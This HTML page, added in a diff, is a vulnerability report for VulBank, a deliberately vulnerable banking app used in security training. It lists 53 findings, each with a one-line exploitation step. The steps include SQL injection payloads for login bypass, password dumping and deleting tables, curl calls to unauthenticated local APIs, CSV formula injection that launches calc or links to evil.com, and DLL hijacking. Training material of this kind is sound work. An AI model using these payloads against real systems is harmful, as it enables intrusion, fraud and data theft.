@@ -1,0 +1,431 @@
+<title>VACA Vulnerability Report</title>
+<meta name="claude:search" content="VACA VulBank vulnerability findings report. Lists 53 security vulnerabilities across 12 categories including SQL injection, broken access control, information disclosure, cryptographic weaknesses, and business logic flaws. Each finding includes severity rating, location, exploitation steps, and evidence. Designed for security training and penetration testing reference.">
+<meta name="claude:viewport-fit-sides" content="cover">
+<style>
+:root {
+  --bg: #0f0f14;
+  --bg-card: #1a1a24;
+  --bg-surface: #22222f;
+  --fg: #e4e4ed;
+  --fg-muted: #9494a8;
+  --accent: #f04c4c;
+  --accent-dim: #b83030;
+  --border: #2e2e3e;
+  --critical: #f04c4c;
+  --high: #f09a1c;
+  --medium: #e4c43c;
+  --low: #6bb86b;
+  --info: #4c9af0;
+  font-family: 'Inter', system-ui, -apple-system, sans-serif;
+  font-size: 15px;
+  line-height: 1.6;
+  color-scheme: dark;
+}
+@media (prefers-color-scheme: light) {
+  :root:not([data-theme="dark"]) {
+    --bg: #f5f5f8;
+    --bg-card: #ffffff;
+    --bg-surface: #eeeef4;
+    --fg: #1a1a24;
+    --fg-muted: #6b6b80;
+    --accent: #c03030;
+    --accent-dim: #8a2020;
+    --border: #d4d4e0;
+    --critical: #c03030;
+    --high: #c07010;
+    --medium: #9a8020;
+    --low: #3a8a3a;
+    --info: #2070c0;
+  }
+}
+:root[data-theme="light"] {
+  --bg: #f5f5f8;
+  --bg-card: #ffffff;
+  --bg-surface: #eeeef4;
+  --fg: #1a1a24;
+  --fg-muted: #6b6b80;
+  --accent: #c03030;
+  --accent-dim: #8a2020;
+  --border: #d4d4e0;
+  --critical: #c03030;
+  --high: #c07010;
+  --medium: #9a8020;
+  --low: #3a8a3a;
+  --info: #2070c0;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+  background: var(--bg);
+  color: var(--fg);
+  padding: 0 max(16px, env(safe-area-inset-left, 0px)) 3rem max(16px, env(safe-area-inset-right, 0px));
+  -webkit-font-smoothing: antialiased;
+}
+.container {
+  max-width: 900px;
+  margin: 0 auto;
+}
+/* Hero */
+.hero {
+  padding: 3.5rem 0 2.5rem;
+  border-bottom: 1px solid var(--border);
+  margin-bottom: 2rem;
+}
+.hero .badge {
+  display: inline-block;
+  font-size: 0.7rem;
+  font-weight: 600;
+  text-transform: uppercase;
+  letter-spacing: 0.08em;
+  color: var(--accent);
+  border: 1px solid var(--accent);
+  border-radius: 4px;
+  padding: 0.2rem 0.6rem;
+  margin-bottom: 1rem;
+}
+.hero h1 {
+  font-size: 2.2rem;
+  font-weight: 700;
+  line-height: 1.15;
+  margin-bottom: 0.5rem;
+  text-wrap: balance;
+}
+.hero p {
+  color: var(--fg-muted);
+  font-size: 1.05rem;
+  max-width: 600px;
+}
+/* Summary tiles */
+.summary-grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fit, minmax(130px, 1fr));
+  gap: 0.75rem;
+  margin-bottom: 2.5rem;
+}
+.tile {
+  background: var(--bg-card);
+  border: 1px solid var(--border);
+  border-radius: 10px;
+  padding: 1rem 1.2rem;
+  text-align: center;
+}
+.tile .num {
+  font-size: 1.8rem;
+  font-weight: 700;
+  line-height: 1.2;
+}
+.tile .lbl {
+  font-size: 0.75rem;
+  text-transform: uppercase;
+  letter-spacing: 0.05em;
+  color: var(--fg-muted);
+  margin-top: 0.2rem;
+}
+.tile.crit .num { color: var(--critical); }
+.tile.high .num { color: var(--high); }
+.tile.med .num { color: var(--medium); }
+.tile.low .num { color: var(--low); }
+.tile.total .num { color: var(--fg); font-size: 2.2rem; }
+
+/* Category sections */
+.category {
+  margin-bottom: 2.5rem;
+}
+.category h2 {
+  font-size: 1.2rem;
+  font-weight: 600;
+  padding-bottom: 0.5rem;
+  border-bottom: 1px solid var(--border);
+  margin-bottom: 0.75rem;
+  display: flex;
+  align-items: center;
+  gap: 0.5rem;
+}
+.category h2 .count {
+  font-size: 0.7rem;
+  font-weight: 500;
+  color: var(--fg-muted);
+  background: var(--bg-surface);
+  border-radius: 99px;
+  padding: 0.1rem 0.5rem;
+}
+.category h2 .sev-critical { color: var(--critical); margin-left: auto; font-size: 0.7rem; }
+.category h2 .sev-high { color: var(--high); margin-left: auto; font-size: 0.7rem; }
+
+/* Finding cards */
+.finding {
+  background: var(--bg-card);
+  border: 1px solid var(--border);
+  border-radius: 8px;
+  padding: 1rem 1.2rem;
+  margin-bottom: 0.5rem;
+  transition: border-color 0.15s;
+}
+.finding:hover {
+  border-color: var(--accent-dim);
+}
+.finding-header {
+  display: flex;
+  align-items: flex-start;
+  gap: 0.75rem;
+  margin-bottom: 0.4rem;
+}
+.sev-badge {
+  flex-shrink: 0;
+  font-size: 0.6rem;
+  font-weight: 700;
+  text-transform: uppercase;
+  letter-spacing: 0.06em;
+  padding: 0.15rem 0.5rem;
+  border-radius: 4px;
+  margin-top: 0.1rem;
+}
+.sev-badge.critical { background: var(--critical); color: #fff; }
+.sev-badge.high { background: var(--high); color: #000; }
+.sev-badge.medium { background: var(--medium); color: #000; }
+.sev-badge.low { background: var(--low); color: #000; }
+.sev-badge.info { background: var(--info); color: #fff; }
+.finding-title {
+  font-weight: 600;
+  font-size: 0.95rem;
+}
+.finding-loc {
+  font-size: 0.78rem;
+  color: var(--fg-muted);
+  font-family: 'JetBrains Mono', 'Cascadia Code', monospace;
+  margin-bottom: 0.3rem;
+}
+.finding-desc {
+  font-size: 0.88rem;
+  color: var(--fg);
+  line-height: 1.5;
+}
+.finding-desc code {
+  font-family: 'JetBrains Mono', 'Cascadia Code', monospace;
+  font-size: 0.82rem;
+  background: var(--bg-surface);
+  padding: 0.1rem 0.35rem;
+  border-radius: 3px;
+}
+.finding-detail {
+  margin-top: 0.5rem;
+  padding-top: 0.5rem;
+  border-top: 1px solid var(--border);
+  font-size: 0.82rem;
+  color: var(--fg-muted);
+}
+.finding-detail strong {
+  color: var(--fg);
+  font-weight: 600;
+}
+.exploit {
+  display: inline-block;
+  font-family: 'JetBrains Mono', 'Cascadia Code', monospace;
+  font-size: 0.8rem;
+  background: var(--bg-surface);
+  border-radius: 4px;
+  padding: 0.2rem 0.5rem;
+  margin-top: 0.3rem;
+  word-break: break-all;
+}
+
+/* Footer */
+.footer {
+  margin-top: 3rem;
+  padding-top: 1.5rem;
+  border-top: 1px solid var(--border);
+  font-size: 0.82rem;
+  color: var(--fg-muted);
+  text-align: center;
+}
+.footer strong { color: var(--accent); }
+</style>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap">
+</head>
+<body>
+<div class="container">
+
+<div class="hero">
+  <span class="badge">Security Assessment</span>
+  <h1>VACA VulBank &mdash; Vulnerability Report</h1>
+  <p>53 findings across 12 categories &middot; Authorized security training only</p>
+</div>
+
+<div class="summary-grid">
+  <div class="tile total"><div class="num">53</div><div class="lbl">Total Findings</div></div>
+  <div class="tile crit"><div class="num">10</div><div class="lbl">Critical</div></div>
+  <div class="tile high"><div class="num">23</div><div class="lbl">High</div></div>
+  <div class="tile med"><div class="num">16</div><div class="lbl">Medium</div></div>
+  <div class="tile low"><div class="num">4</div><div class="lbl">Low / Info</div></div>
+</div>
+
+<div id="report"></div>
+
+<div class="footer">
+  <strong>VACA VulBank</strong> &mdash; Deliberately vulnerable for authorized security training.
+  Do not use on production systems or without explicit authorization.
+</div>
+
+</div>
+
+<script>
+const data = [
+  {
+    name: "Authentication &amp; Session Management",
+    count: "5 findings",
+    findings: [
+      { severity: "medium", title: "No Password Policy", loc: "auth.c:145–152 — ValidatePasswordPolicy()", desc: "Always returns TRUE. Empty passwords, single characters, and dictionary words accepted.", exploit: "Register with password \"\" or \"a\" — no validation." },
+      { severity: "critical", title: "Plaintext Password Storage", loc: "auth.c:79–114 — SaveCredentialsToFile()", desc: "\"Remember Me\" saves credentials in plaintext JSON to <code>%APPDATA%\\VulnBank\\credentials.json</code>. Backup saved to <code>.bak</code>.", exploit: "Read %APPDATA%\\VulnBank\\credentials.json — password in plaintext." },
+      { severity: "medium", title: "Password Visible in Memory", loc: "ui.c — LoginProc()", desc: "Password stored in stack variables and global <code>g_currentUser</code>. Readable via Cheat Engine, WinSpy, or memory debugger.", exploit: "Attach debugger, search memory for password string." },
+      { severity: "high", title: "Hidden Plaintext Password Control", loc: "ui.c:165–166 — CreateLoginWindow()", desc: "Hidden STATIC control (ID_LOGIN_PASS_PLAIN) mirrors password in plaintext. Spy++ enumerates and reads it.", exploit: "Use Spy++ to find disabled STATIC control and read its text." },
+      { severity: "low", title: "Show Password Toggle", loc: "ui.c:46–61 — LoginProc()", desc: "Show Password checkbox unmasks field, making password readable via screen capture or shoulder surfing." }
+    ]
+  },
+  {
+    name: "SQL Injection",
+    count: "12 findings",
+    findings: [
+      { severity: "critical", title: "Login Bypass", loc: "database.c:67–68 — LoginUser()", desc: "Username/password directly interpolated into SQL query.", exploit: "<code>admin' --</code> as username bypasses authentication." },
+      { severity: "high", title: "User Search SQLi", loc: "banking.c:197–199 — SearchUsers()", desc: "Search query interpolated directly with LIKE clause.", exploit: "<code>' UNION SELECT id,password FROM users--</code> leaks all passwords." },
+      { severity: "critical", title: "Transfer Recipient SQLi", loc: "banking.c:18–19 — TransferMoney()", desc: "Recipient username directly interpolated into SELECT query.", exploit: "<code>' UNION SELECT 1, 999999--</code> bypasses balance check." },
+      { severity: "high", title: "Transfer Description SQLi", loc: "banking.c:75–79 — TransferMoney()", desc: "Description field directly interpolated into INSERT.", exploit: "<code>'); DELETE FROM users;--</code> causes data loss." },
+      { severity: "critical", title: "Deposit Amount SQLi", loc: "banking.c:289–292 — DepositMoney()", desc: "Amount directly interpolated into UPDATE.", exploit: "<code>0; UPDATE users SET balance=999999 WHERE username='admin'--</code>" },
+      { severity: "high", title: "Loan Application SQLi", loc: "banking.c:326–331 — ApplyForLoan()", desc: "Purpose field directly interpolated into INSERT.", exploit: "<code>'); UPDATE users SET balance=99999 WHERE id=1;--</code>" },
+      { severity: "critical", title: "API User Search", loc: "api.c:93 — /api/search", desc: "Search term interpolated with credit_card and card_holder.", exploit: "<code>/api/search?q=' UNION SELECT id,password,cc,cc FROM users--</code>" },
+      { severity: "high", title: "Shop Purchase SQLi", loc: "api.c:305–309 — Shop purchase", desc: "item_id and quantity interpolated into price calculation.", exploit: "<code>item_id=1&quantity=0 UNION SELECT 0.01</code> buys items at near-zero price." },
+      { severity: "critical", title: "Admin Refund SQLi", loc: "api.c:179 — Admin refund", desc: "amount and user_id directly interpolated into UPDATE.", exploit: "<code>amount=99999&user_id=1</code> adds arbitrary funds." },
+      { severity: "high", title: "Registration SQLi", loc: "api.c:204–208 — Registration", desc: "Username field directly interpolated into INSERT.", exploit: "<code>admin','admin','admin','123','12/26','admin',99999)--</code>" },
+      { severity: "high", title: "Proxy Config SQLi", loc: "proxy.c:29–31 — SaveProxyConfig()", desc: "Host field interpolated into INSERT OR REPLACE.", exploit: "Host field with SQL injection payload." },
+      { severity: "critical", title: "Password Reset SQLi", loc: "api.c:120 — /api/reset_password", desc: "Username and new_password directly interpolated.", exploit: "<code>/api/reset_password?username=admin&new_password=hacked' WHERE 1=1--</code>" }
+    ]
+  },
+  {
+    name: "Broken Access Control / IDOR",
+    count: "5 findings",
+    findings: [
+      { severity: "critical", title: "API Transfer — No Authentication", loc: "api.c — /api/transfer", desc: "No auth required. Anyone on port 47823 can call it.", exploit: "<code>curl \"http://127.0.0.1:47823/api/transfer?from=1&to=2&amount=99999\"</code>" },
+      { severity: "critical", title: "API Deposit — IDOR", loc: "api.c — /api/deposit", desc: "user_id is user-supplied. Deposit to or withdraw from any account.", exploit: "<code>curl \"http://127.0.0.1:47823/api/deposit?user_id=3&amount=5000\"</code>" },
+      { severity: "high", title: "Self-Approval of Loans", loc: "banking.c:355–356 — ApproveLoan()", desc: "No admin role check. Any user can approve their own loan.", exploit: "Apply for a loan, then click Approve Selected — funds disbursed immediately." },
+      { severity: "critical", title: "All API Endpoints Unauthenticated", loc: "api.c — All endpoints", desc: "No authentication tokens, session cookies, or API keys required.", exploit: "Any process on the machine can call any API." },
+      { severity: "high", title: "User-Controlled Interest Rate", loc: "banking.c:303–305 — ApplyForLoan()", desc: "Interest rate supplied by user with no minimum enforcement.", exploit: "Set interest rate to 0% for an interest-free loan." }
+    ]
+  },
+  {
+    name: "Information Disclosure",
+    count: "5 findings",
+    findings: [
+      { severity: "medium", title: "User Enumeration via Login", loc: "ui.c:108–117 — LoginProc()", desc: "Different error messages for wrong password vs user not found.", exploit: "Different error messages confirm valid usernames." },
+      { severity: "high", title: "API User List", loc: "api.c:65–84 — /api/users", desc: "Returns all users with credit card numbers, CVV, and expiry dates.", exploit: "<code>curl http://127.0.0.1:47823/api/users</code>" },
+      { severity: "high", title: "API User Search Disclosure", loc: "api.c:86–110 — /api/search", desc: "Exposes credit card numbers via search.", exploit: "<code>curl \"http://127.0.0.1:47823/api/search?q=4111\"</code>" },
+      { severity: "high", title: "API Config Disclosure", loc: "api.c:144–149 — /api/config", desc: "Exposes API keys and Docker configuration.", exploit: "<code>curl http://127.0.0.1:47823/api/config</code>" },
+      { severity: "medium", title: "User Search in Banking", loc: "banking.c:192–215 — SearchUsers()", desc: "Transfer recipient search exposes all usernames.", exploit: "Search for \"a\" to enumerate all users starting with 'a'." }
+    ]
+  },
+  {
+    name: "Cryptographic Weaknesses",
+    count: "2 findings",
+    findings: [
+      { severity: "medium", title: "MD5 Hash Usage", loc: "auth.c:47–74 — MD5Hash()", desc: "MD5 is cryptographically broken. Collision attacks are practical.", exploit: "Uses CALG_MD5 with Windows CryptoAPI — collisions trivial." },
+      { severity: "low", title: "MD5 Stored Alongside Plaintext", loc: "auth.c:88–98 — SaveCredentialsToFile()", desc: "MD5 hash stored alongside plaintext password, giving false sense of security." }
+    ]
+  },
+  {
+    name: "Insecure Data Storage",
+    count: "4 findings",
+    findings: [
+      { severity: "critical", title: "Plaintext Credentials File", loc: "auth.c:79–114", desc: "World-readable JSON at %APPDATA%\\VulnBank\\credentials.json with plaintext password.", exploit: "Open the file — credentials in plaintext." },
+      { severity: "high", title: "Credentials in Windows Registry", loc: "registry_vuln.c:10–43", desc: "API keys, proxy config, and password hashes in HKCU\\Software\\VulnBank in plaintext.", exploit: "Open regedit, navigate to HKCU\\Software\\VulnBank." },
+      { severity: "high", title: "API Key in Registry", loc: "registry_vuln.c:38–43 — SaveApiKeyToRegistry()", desc: "Stripe test API key stored under api_key and app_config keys." },
+      { severity: "medium", title: "Hidden Plaintext Password Control", loc: "ui.c:165–166", desc: "Password mirrored to hidden disabled STATIC control readable via Spy++." }
+    ]
+  },
+  {
+    name: "Business Logic Flaws",
+    count: "7 findings",
+    findings: [
+      { severity: "high", title: "Negative Deposit (Unauthorized Withdrawal)", loc: "banking.c:285–295 — DepositMoney()", desc: "No validation that deposit amount is positive. Negative amounts withdraw money.", exploit: "Deposit -1000 to withdraw $1000 from any account." },
+      { severity: "high", title: "Balance Check Bypass via SQLi", loc: "banking.c:37–42 — TransferMoney()", desc: "Balance check can be bypassed via SQL injection in the toUsername parameter.", exploit: "Send money with a crafted username that returns a high balance." },
+      { severity: "low", title: "Self-Transfer Prevention Bypass", loc: "banking.c:32–34 — TransferMoney()", desc: "Self-transfer check can be bypassed via SQL injection in recipient lookup." },
+      { severity: "medium", title: "One-Click Transfer — No Confirmation", loc: "ui.c — Transfer window", desc: "No confirmation dialog before sending money." },
+      { severity: "medium", title: "No 2FA / OTP", loc: "All banking operations", desc: "No two-factor authentication for any financial operation." },
+      { severity: "medium", title: "Unlimited Loan Applications", loc: "banking.c:299–334 — ApplyForLoan()", desc: "No limit on loan applications." },
+      { severity: "medium", title: "No Repayment Tracking", loc: "banking.c — Loans", desc: "Approved loans have no repayment mechanism." }
+    ]
+  },
+  {
+    name: "CSV Injection",
+    count: "3 findings",
+    findings: [
+      { severity: "high", title: "Chit Fund CSV Export", loc: "chitfund.c:77–79 — ExportChitFundsCSV()", desc: "Chit fund names/descriptions not sanitized in CSV export. Excel formulas execute on open.", exploit: "Create chit fund named <code>=CMD|'/C calc'!A0</code>, export CSV, open in Excel." },
+      { severity: "high", title: "Transactions CSV Export", loc: "banking.c:261–269 — ExportTransfersCSV()", desc: "Transfer descriptions not sanitized in CSV export.", exploit: "Transfer with description <code>=HYPERLINK(\"http://evil.com\",\"Click me\")</code>" },
+      { severity: "high", title: "API CSV Export", loc: "api.c:151–166 — /api/export/csv", desc: "API CSV export endpoint doesn't sanitize user-controlled fields." }
+    ]
+  },
+  {
+    name: "DLL Hijacking",
+    count: "1 finding",
+    findings: [
+      { severity: "high", title: "Unsafe LoadLibrary Call", loc: "dll_hijack.c:5–11 — LoadPluginDll()", desc: "Loads cryptopp.dll with relative path. Windows search order hijacking.", exploit: "Place malicious cryptopp.dll in application directory." }
+    ]
+  },
+  {
+    name: "Proxy / Network Attacks",
+    count: "3 findings",
+    findings: [
+      { severity: "info", title: "API Requests Route Through Proxy", loc: "http_client.c:19–31, proxy.c:70–91", desc: "When proxy is enabled, all API requests route through configured proxy (e.g. Burp Suite). All banking operations interceptable.", exploit: "Configure proxy to 127.0.0.1:8080, enable Burp, intercept and modify banking requests." },
+      { severity: "low", title: "Proxy Request Forwarding", loc: "proxy.c:71–91 — ForwardRequestToProxy()", desc: "Raw HTTP requests forwarded to proxy for logging." },
+      { severity: "medium", title: "No TLS on Internal API", loc: "httpserver.c — All", desc: "Internal HTTP server on 127.0.0.1:47823 with no TLS encryption." }
+    ]
+  },
+  {
+    name: "Race Conditions",
+    count: "3 findings",
+    findings: [
+      { severity: "high", title: "Transfer Balance Check Race", loc: "banking.c:37–42 — TransferMoney()", desc: "Balance check and update are separate operations with no transaction isolation.", exploit: "Send multiple simultaneous transfer requests — balance check passes for all before any completes." },
+      { severity: "high", title: "Deposit Race Condition", loc: "banking.c:289–292 — DepositMoney()", desc: "No atomicity on balance update." },
+      { severity: "high", title: "Loan Approval Race", loc: "banking.c:360–371 — ApproveLoan()", desc: "Reads loan details, updates balance, updates loan status — no transaction isolation." }
+    ]
+  },
+  {
+    name: "No Rate Limiting / Account Lockout",
+    count: "3 findings",
+    findings: [
+      { severity: "medium", title: "Infinite Login Attempts", loc: "ui.c — LoginProc()", desc: "No account lockout mechanism." },
+      { severity: "medium", title: "No API Rate Limiting", loc: "httpserver.c — HTTP server", desc: "No rate limiting on any API endpoint." },
+      { severity: "medium", title: "Unlimited Transfers", loc: "banking.c — Transfer operations", desc: "No daily/weekly transfer limits." }
+    ]
+  }
+];
+
+const report = document.getElementById('report');
+data.forEach(cat => {
+  const section = document.createElement('div');
+  section.className = 'category';
+  let html = `<h2>${cat.name} <span class="count">${cat.count}</span>`;
+  const sevs = cat.findings.map(f => f.severity);
+  const crits = sevs.filter(s => s === 'critical').length;
+  const highs = sevs.filter(s => s === 'high').length;
+  if (crits) html += `<span class="sev-critical">${crits} critical</span>`;
+  else if (highs) html += `<span class="sev-high">${highs} high</span>`;
+  html += '</h2>';
+  cat.findings.forEach(f => {
+    html += `<div class="finding">
+      <div class="finding-header">
+        <span class="sev-badge ${f.severity}">${f.severity}</span>
+        <div>
+          <div class="finding-title">${f.title}</div>
+          <div class="finding-loc">${f.loc}</div>
+        </div>
+      </div>
+      <div class="finding-desc">${f.desc}</div>
+      <div class="finding-detail">
+        <strong>Exploitation:</strong>
+        <div class="exploit">${f.exploit}</div>
+      </div>
+    </div>`;
+  });
+  section.innerHTML = html;
+  report.appendChild(section);
+});
+</script>
+</body>
+</html>
